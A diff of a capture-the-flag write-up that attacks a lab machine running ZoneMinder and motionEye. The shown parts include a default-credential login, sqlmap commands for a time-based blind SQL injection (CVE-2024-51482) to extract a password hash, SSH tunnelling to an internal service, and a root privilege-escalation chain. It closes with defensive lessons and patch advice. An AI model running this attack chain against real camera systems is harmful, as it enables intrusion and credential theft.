@@ -40,7 +40,7 @@ chain: ["Default creds", "Blind SQLi", "SSH", "motionEye", "root"]
 echo "10.129.x.x cctv.htb" | sudo tee -a /etc/hosts
 ```
 
-ZoneMinder session cookies expire quickly. Grab a fresh one immediately before any sqlmap run or every request 401s.
+ZoneMinder session cookies expire quickly. I had to get a fresh one right before every sqlmap run, because with an old one every request returns a 401.
 
 ---
 
@@ -61,9 +61,7 @@ PORT   STATE SERVICE VERSION
 |_http-title: SecureVision CCTV & Security Solutions
 ```
 
-Two ports. The page title is flavour text; the real target is ZoneMinder at `/zm/`.
-
-Only SSH and HTTP means the entire foothold has to come out of the web application, and any privesc is likely to involve something not visible from outside. Worth keeping in mind before spending time on the SSH banner.
+Two ports, and I had no login for SSH. So the whole foothold had to come out of the web application. The page title is only decoration, the real target is ZoneMinder at `/zm/`.
 
 ---
 
@@ -71,7 +69,7 @@ Only SSH and HTTP means the entire foothold has to come out of the web applicati
 
 ### ZoneMinder default credentials
 
-`http://cctv.htb/zm/` presents a ZoneMinder login. `admin:admin` works.
+`http://cctv.htb/zm/` shows a ZoneMinder login. Before looking for a bug I tried the default login, and `admin:admin` works. I did the same with `curl`, because I needed the session cookie later.
 
 ```bash
 curl -s -c cookies.txt -X POST "http://cctv.htb/zm/index.php" \
@@ -88,9 +86,9 @@ grep ZMSESSID cookies.txt
 
 The version sits in the top right of the console: `v1.37.63`. That number decides which advisory applies. It is past the CVE-2023-26035 patch boundary at 1.37.33, so unauthenticated RCE is off the table, but it falls inside the CVE-2024-51482 range at or below 1.37.64.
 
-### Internal services (post-foothold)
+### Two services that only listen on the inside
 
-Recorded here for continuity; discovered after SSH access as `mark`.
+I found these later, after I got SSH access as `mark`. I put them here to keep the enumeration together.
 
 ```bash
 ss -tlnp
@@ -133,7 +131,7 @@ SESS=$(grep ZMSESSID cookies.txt | awk '{print $NF}')
 echo "[*] Session: $SESS"
 ```
 
-Enumerate usernames before going after anything expensive:
+Every character costs time, so I asked for the usernames first:
 
 ```bash
 sqlmap -u 'http://cctv.htb/zm/index.php?view=request&request=event&action=removetag&tid=1' \
@@ -153,7 +151,7 @@ sqlmap -u 'http://cctv.htb/zm/index.php?view=request&request=event&action=remove
 
 `--technique=T` restricts sqlmap to time-based only. Boolean detection misfired against this query structure, and letting sqlmap try everything wastes requests on techniques that will not land. `--no-cast` avoids a CAST wrapper that breaks extraction here.
 
-Now target the one hash that matters:
+`mark` was the only name besides `admin`, so I went after that one hash:
 
 ```bash
 sqlmap -u 'http://cctv.htb/zm/index.php?view=request&request=event&action=removetag&tid=1' \
@@ -177,7 +175,7 @@ Parameter: tid (GET)
 
 A bcrypt hash over a time-based channel is roughly a second per character. Enumerating usernames first, then pulling exactly one hash, is the difference between minutes and hours.
 
-Crack the hash offline, then:
+I cracked the hash offline and tried the password on SSH:
 
 ```bash
 ssh mark@cctv.htb
@@ -212,7 +210,7 @@ Authorization as sa_mark successful. Command issued: disk-info. Outcome: success
 Authorization as sa_mark successful. Command issued: status. Outcome: success. 2026-03-07 19:35:05
 ```
 
-`sa_mark` authenticates to something and issues `disk-info` and `status`. No path from `mark` to `sa_mark` surfaced, and `/home/sa_mark` is not readable. Noted and set aside.
+`sa_mark` authenticates to something and issues `disk-info` and `status`. I found no way from `mark` to `sa_mark`, and `/home/sa_mark` is not readable, so I left it there.
 
 ### SSH tunnel to motionEye
 
@@ -224,7 +222,7 @@ ssh -N -L 9765:127.0.0.1:8765 mark@cctv.htb
 
 `-N` opens no remote shell, since the connection exists only to carry the forward. The tunnel terminates on the target and connects to `127.0.0.1:8765` from the target's perspective, which is why a service bound to loopback is reachable at all.
 
-Browse to `http://127.0.0.1:9765`.
+After that I could open motionEye at `http://127.0.0.1:9765`.
 
 ### Plaintext credentials in config
 
@@ -313,6 +311,13 @@ cat /root/root.txt
 - **Client-side validation lives on the attacker's machine.** One line in the console removes it. Any field validated only in the browser should be treated as unvalidated.
 - **`ss -tlnp` on every foothold.** Loopback-bound services are invisible to the external scan and are usually the ones written assuming a trusted caller. That assumption is what an SSH forward breaks.
 - **Check what user a daemon runs as before judging an injection.** The same filename injection against a service running as a low-privileged user would have been a lateral step. Against root it is the whole privesc.
+
+If this were a real network, I would advise the owner to:
+
+- Change the default ZoneMinder password, and update ZoneMinder to 1.37.65 or later
+- Update motionEye to 0.43.1b5 or later
+- Run Motion as its own user, so a mistake in one field does not give root
+- Use a different password for SSH than for the camera software
 
 ---
 
